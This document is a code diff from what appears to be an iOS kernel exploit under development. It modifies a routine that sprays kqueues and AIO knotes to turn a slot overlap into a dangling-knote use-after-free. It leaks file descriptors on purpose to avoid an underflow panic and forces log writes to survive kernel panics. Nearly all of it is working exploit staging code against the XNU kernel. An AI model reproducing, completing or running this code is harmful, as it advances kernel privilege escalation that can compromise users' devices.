@@ -82,7 +82,8 @@ static void p205_log(NSString *s) {
     if (g_p205_lfd >= 0 && c) {
         write(g_p205_lfd, c, strlen(c));
         write(g_p205_lfd, "\n", 1);
-        fsync(g_p205_lfd);   /* survives a kernel panic right after this line */
+        fsync(g_p205_lfd);
+        fcntl(g_p205_lfd, F_FULLFSYNC);   /* flash commit — survives kernel panic */
     }
 }
 
@@ -491,7 +492,9 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
     NSString *lp = [docs stringByAppendingPathComponent:@"p205h_log.txt"];
     int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
     g_p205_lfd = lfd;
-    p205_log([NSString stringWithFormat:@"=== p205h session %@ BUILD p205h-stage2-refdebt-reclaim-v1 ===", LabLocalMilitaryNow() ?: @"?"]);
+    int dirfd = open(docs.fileSystemRepresentation, O_RDONLY);
+    if (dirfd >= 0) { fsync(dirfd); close(dirfd); }   /* persist APFS directory entry so log survives panic */
+    p205_log([NSString stringWithFormat:@"=== p205h session %@ BUILD p205h-stage2-v2-dirfsync-leakunsafe-closeonlyoverlap ===", LabLocalMilitaryNow() ?: @"?"]);
     p205_log([NSString stringWithFormat:@"machine %@ os %@  hasKread=NO  purpose: turn p205 overlap into tracked dangling-knote UAF on one awe slot", [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @"?"]);
 
     NSFileManager *fm = [NSFileManager defaultManager];
@@ -503,6 +506,7 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
     NSString *fp = [docs stringByAppendingPathComponent:@"p205h_backing.bin"];
     int file = open(fp.fileSystemRepresentation, O_CREAT | O_RDWR | O_TRUNC, 0644);
     if (file < 0) { p205_log([NSString stringWithFormat:@"STOP backing open errno=%d", errno]); if (lfd >= 0) close(lfd); return @"p205h: backing open failed"; }
+    { int dfd = open(docs.fileSystemRepresentation, O_RDONLY); if (dfd >= 0) { fsync(dfd); close(dfd); } }
     void *wbuf = malloc(131072);
     if (wbuf) { memset(wbuf, 0x61, 131072); if (write(file, wbuf, 131072) != 131072) {} fsync(file); }
     free(wbuf);
@@ -562,6 +566,8 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
     uint64_t overlapNewTag = 0;  /* udata of fresh spray knote at X */
     int vskq[4] = { -1, -1, -1, -1 };
     int kqT = -1;                /* vskq fd that holds the knote with sdata == X */
+    int leakedKeepFds[96]; int nLeakedKeeps = 0;   /* intentionally kept open so no un-overlapped 2nd put fires */
+    int leakedSprayFds[384]; int nLeakedSpray = 0;
 
     for (int r = 0; r < rounds; r++) {
         if ([fm fileExistsAtPath:killPath]) { p205_log([NSString stringWithFormat:@"[hunt] kill switch at r%d — clean stop", r]); break; }
@@ -605,12 +611,14 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
         usleep(15000);
 
         uint64_t preSd[64], preUd[64];
-        int nPre = p205_harvest_sdata(keep, preSd, preUd, 64, NULL);
-        if (nPre == 0) {
-            if (r < 8 || r % 16 == 0) p205_log([NSString stringWithFormat:@"[r%d] EAGAIN pre-close keepSdata=0 (close is no-op target)", r]);
+        int totKevPre = 0;
+        int nPre = p205_harvest_sdata(keep, preSd, preUd, 64, &totKevPre);
+        if (totKevPre == 0) {
+            if (r < 8 || r % 16 == 0) p205_log([NSString stringWithFormat:@"[r%d] EAGAIN pre-close keep EVFILT_AIO knotes=0 (close is guaranteed no-op)", r]);
             close(keep);
             continue;
         }
+        if (nPre == 0) p205_log([NSString stringWithFormat:@"[r%d] keep has totKev=%d but 0 kernel-band sdata — treating as live knotes (will leak unless overlap)", r, totKevPre]);
         p205_log([NSString stringWithFormat:@"[r%d] pre-close keep knotesWithSdata=%d firstSdata=0x%llx", r, nPre, (unsigned long long)preSd[0]]);
 
         /* <=4 in-type spray */
@@ -641,13 +649,16 @@ static int p205h_count_sdata(int kqfd, uint64_t target) {
         }
         p205_log([NSString stringWithFormat:@"[r%d] <=4 spray ok=%d OVERLAP=%d", r, vOk, ovN]);
         if (ovN == 0) {
-            /* no overlap: close(keep) cleanly and close these 4 spray kqueues after letting budget drain */
-            close(keep);
+            /* SAFETY LAW (from 17:35:49 panic): closing `keep` when it still holds knotes and spray MISSED
+               the freed slot detaches a knote whose awe has rc==0 -> underflow panic on an UNRECLAIMED slot.
+               Leak `keep` and its spray kqueues instead so NO second-put fires on an unverified target. */
+            if (nLeakedKeeps < 96) leakedKeepFds[nLeakedKeeps++] = keep;
             for (int i = 0; i < 4; i++) {
-                int e = aio_error(&vcb[i]);
-                if (e != EINPROGRESS && e != EINVAL) (void)aio_return(&vcb[i]);
-                if (vq[i] >= 0) close(vq[i]);
+                if (vq[i] >= 0 && nLeakedSpray < 384) leakedSprayFds[nLeakedSpray++] = vq[i];
             }
+            p205_log([NSString stringWithFormat:@"  [r%d] OVERLAP=0 with keep totKev=%d -> LEAKING keep + spray fds (no close; nLeakedKeeps=%d). Continuing hunt for an OVERLAPPED round.", r, totKevPre, nLeakedKeeps]);
+            (void)leakedKeepFds; (void)leakedSprayFds;
+            if (nLeakedKeeps >= 80) { p205_log(@"leak cap approaching — clean stop without touching leaked kqueues."); break; }
             continue;
         }
 
